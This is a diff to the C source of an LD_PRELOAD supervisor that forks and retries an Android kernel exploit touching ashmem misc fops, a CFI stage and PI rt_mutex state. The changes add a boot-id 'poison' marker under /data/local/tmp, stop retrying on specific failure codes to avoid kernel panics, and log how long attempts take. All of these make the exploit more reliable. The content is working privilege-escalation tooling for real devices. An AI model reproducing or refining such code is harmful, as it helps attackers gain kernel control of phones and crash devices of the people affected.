@@ -1,7 +1,8 @@
 #include "common.h"
 
+#include <time.h>
+
 #define DEFAULT_EXPLOIT_ATTEMPTS 16
-#define DEFAULT_PSELECT_DELAY_USEC 20000
 
 static int env_int(const char *name, int fallback, int min, int max) {
   const char *value = getenv(name);
@@ -18,13 +19,42 @@ static int env_int(const char *name, int fallback, int min, int max) {
   return (int)parsed;
 }
 
-static int attempt_delay_usec(int base_delay, int attempt) {
-  static const int offsets[] = {
-    0, 10000, 30000, 5000, 20000, -5000, 40000, 15000,
-  };
-  int count = (int)(sizeof(offsets) / sizeof(offsets[0]));
-  int delay = base_delay + offsets[(attempt - 1) % count];
-  return delay < 0 ? 0 : delay;
+/* A failed CFI stage that could not restore ashmem_misc.fops poisons this
+ * boot: opening /dev/ashmem now captures f_op == NULL and closing it later
+ * dies in filp_close (CFI failure -> blackbox reboot).  Record the boot_id so
+ * a re-run in the same boot refuses to start; a reboot clears it. */
+#define POISON_PATH "/data/local/tmp/.cve_miscfops_poison"
+
+static int read_boot_id(char *out, size_t cap) {
+  int fd = open("/proc/sys/kernel/random/boot_id", O_RDONLY | O_CLOEXEC);
+  if (fd < 0) return 0;
+  ssize_t n = read(fd, out, cap - 1);
+  close(fd);
+  if (n <= 0) return 0;
+  out[n] = 0;
+  return 1;
+}
+
+static int poison_same_boot(void) {
+  char cur[64] = {0}, saved[64] = {0};
+  if (!read_boot_id(cur, sizeof(cur))) return 0;
+  int fd = open(POISON_PATH, O_RDONLY | O_CLOEXEC);
+  if (fd < 0) return 0;
+  ssize_t n = read(fd, saved, sizeof(saved) - 1);
+  close(fd);
+  if (n <= 0) return 0;
+  saved[n] = 0;
+  return strncmp(cur, saved, sizeof(saved)) == 0;
+}
+
+static void poison_mark(void) {
+  char cur[64] = {0};
+  if (!read_boot_id(cur, sizeof(cur))) return;
+  int fd = open(POISON_PATH, O_WRONLY | O_CREAT | O_TRUNC | O_CLOEXEC, 0666);
+  if (fd < 0) return;
+  ssize_t w = write(fd, cur, strlen(cur));
+  (void)w;
+  close(fd);
 }
 
 __attribute__((constructor)) static void load(void) {
@@ -36,11 +66,15 @@ __attribute__((constructor)) static void load(void) {
   set_unbuffer();
   open_log();
   
+  if (poison_same_boot()) {
+    pr_error("previous attempt left ashmem_misc.fops patched in THIS boot; "
+             "reboot before running the exploit again\n");
+    _exit(1);
+  }
   int max_attempts = env_int(
       "EXPLOIT_ATTEMPTS", DEFAULT_EXPLOIT_ATTEMPTS, 1, 64);
-  int base_delay = env_int(
-      "PSELECT_DELAY_USEC", DEFAULT_PSELECT_DELAY_USEC, 0, 1000000);
-  if (getenv("SLIDE_ONLY")) {
+  int slide_only = getenv("SLIDE_ONLY") != NULL;
+  if (slide_only) {
     max_attempts = 1;
   }
 
@@ -52,18 +86,18 @@ __attribute__((constructor)) static void load(void) {
   unsetenv("LD_PRELOAD");
   char *argv[] = {"preload.so", NULL};
 
-  pr_success("preload supervisor pid=%d attempts=%d base_delay=%d\n",
-             getpid(), max_attempts, base_delay);
+  pr_success("preload supervisor pid=%d attempts=%d\n",
+             getpid(), max_attempts);
 
+  struct timespec t0;
+  clock_gettime(CLOCK_MONOTONIC, &t0);
+  int ran = 0;
   for (int attempt = 1; attempt <= max_attempts; attempt++) {
-    int delay_usec = attempt_delay_usec(base_delay, attempt);
+    ran = attempt;
     pid_t child = SYSCHK(fork());
     if (child == 0) {
-      char delay[16];
-      snprintf(delay, sizeof(delay), "%d", delay_usec);
-      SYSCHK(setenv("PSELECT_DELAY_USEC", delay, 1));
-      pr_success("exploit attempt=%d/%d pid=%d delay=%d\n",
-                 attempt, max_attempts, getpid(), delay_usec);
+      pr_success("exploit attempt=%d/%d pid=%d\n",
+                 attempt, max_attempts, getpid());
       _exit(run_exploit(1, argv));
     }
 
@@ -73,15 +107,40 @@ __attribute__((constructor)) static void load(void) {
       waited = waitpid(child, &status, 0);
     } while (waited < 0 && errno == EINTR);
     if (waited < 0) {
-      pr_error("waitpid attempt=%d pid=%d errno=%d\n",
-               attempt, child, errno);
+      /* A reaped/ESRCH child leaves status meaningless: never treat it as
+       * success.  Stop this boot instead of misclassifying it. */
+      pr_warning("waitpid attempt=%d pid=%d errno=%d; stopping\n",
+                 attempt, child, errno);
+      break;
     }
     if (WIFEXITED(status) && WEXITSTATUS(status) == 0) {
-      pr_success("exploit completed attempt=%d/%d\n", attempt, max_attempts);
-      if (self_preload[0]) {
+      struct timespec t1;
+      clock_gettime(CLOCK_MONOTONIC, &t1);
+      long ms = (t1.tv_sec - t0.tv_sec) * 1000 +
+                (t1.tv_nsec - t0.tv_nsec) / 1000000;
+      pr_success("exploit completed attempt=%d/%d elapsed_ms=%ld\n",
+                 attempt, max_attempts, ms);
+      if (self_preload[0] && !slide_only) {
         unlink(self_preload);
       }
       return;
+    }
+    if (WIFEXITED(status) && WEXITSTATUS(status) == 2) {
+      /* Stamp/trigger never produced a usable chain.  Retrying in this boot
+       * can walk the half-built PI state and panic (rt_mutex_adjust_prio_
+       * chain), so stop here and let the caller reboot first. */
+      pr_warning("stamp/PI stage failed; not retrying in this boot "
+                 "(reboot before the next attempt)\n");
+      break;
+    }
+    if (WIFEXITED(status) && WEXITSTATUS(status) == 3) {
+      /* CFI failed and ashmem_misc.fops could not be restored.  A new
+       * attempt would open /dev/ashmem with f_op == NULL and any close()
+       * later dies in filp_close (CFI failure -> blackbox reboot). */
+      pr_warning("CFI failed and misc_fops restore failed; not retrying in "
+                 "this boot (reboot first)\n");
+      poison_mark();
+      break;
     }
 
     if (WIFSIGNALED(status)) {
@@ -94,6 +153,6 @@ __attribute__((constructor)) static void load(void) {
     }
   }
 
-  pr_error("exploit failed after %d independent attempts\n", max_attempts);
+  pr_error("exploit failed after %d attempt(s)\n", ran);
   _exit(1);
 }
